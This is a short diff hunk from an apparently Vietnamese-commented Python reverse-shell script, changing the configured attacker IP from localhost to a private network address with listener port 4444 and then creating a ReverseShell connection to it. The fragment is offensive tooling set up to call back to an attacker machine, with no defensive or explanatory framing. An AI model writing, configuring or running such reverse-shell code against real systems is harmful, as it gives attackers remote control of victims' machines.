@@ -129,7 +129,7 @@ if __name__ == '__main__':
     # ============================================
     # CẤU HÌNH - THAY ĐỔI THEO MÔI TRƯỜNG CỦA BẠN
     # ============================================
-    ATTACKER_IP = '127.0.0.1'  # IP của máy attacker
+    ATTACKER_IP = '192.168.148.128'  # IP của máy attacker
     ATTACKER_PORT = 4444            # Port listener
     
     shell = ReverseShell(ATTACKER_IP, ATTACKER_PORT)
